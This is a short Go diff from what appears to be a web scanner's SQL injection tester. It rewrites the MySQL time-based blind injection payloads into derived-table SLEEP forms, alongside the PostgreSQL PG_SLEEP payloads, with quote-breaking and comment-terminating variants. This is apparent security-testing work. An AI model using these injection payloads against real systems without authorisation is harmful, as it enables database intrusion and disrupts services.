@@ -250,11 +250,14 @@ func (t *tester) booleanBased(ctx context.Context, b1 *httpx.Exchange) *finding.
 
 // timeTemplates are SLEEP-style payloads; {d} is the delay in seconds.
 var timeTemplates = []struct{ dbms, tmpl string }{
-	{"MySQL", " AND SLEEP({d})"},
-	{"MySQL", "' AND SLEEP({d}) AND '1'='1"},
-	{"MySQL", `" AND SLEEP({d}) AND "1"="1`},
-	{"MySQL", "' AND SLEEP({d})-- -"},
-	{"MySQL", "') AND SLEEP({d}) AND ('1'='1"},
+	// MySQL's SLEEP() in a WHERE clause runs once per row examined (minutes
+	// on a table scan) or never (no row matches); in a derived table it runs
+	// once, whatever the rows.
+	{"MySQL", " AND (SELECT 1 FROM (SELECT SLEEP({d}))x)"},
+	{"MySQL", "' AND (SELECT 1 FROM (SELECT SLEEP({d}))x) AND '1'='1"},
+	{"MySQL", `" AND (SELECT 1 FROM (SELECT SLEEP({d}))x) AND "1"="1`},
+	{"MySQL", "' AND (SELECT 1 FROM (SELECT SLEEP({d}))x)-- -"},
+	{"MySQL", "') AND (SELECT 1 FROM (SELECT SLEEP({d}))x) AND ('1'='1"},
 	{"PostgreSQL", " AND 1=(SELECT 1 FROM PG_SLEEP({d}))"},
 	{"PostgreSQL", "' AND 1=(SELECT 1 FROM PG_SLEEP({d}))-- -"},
 	{"PostgreSQL", "';SELECT PG_SLEEP({d})-- -"},
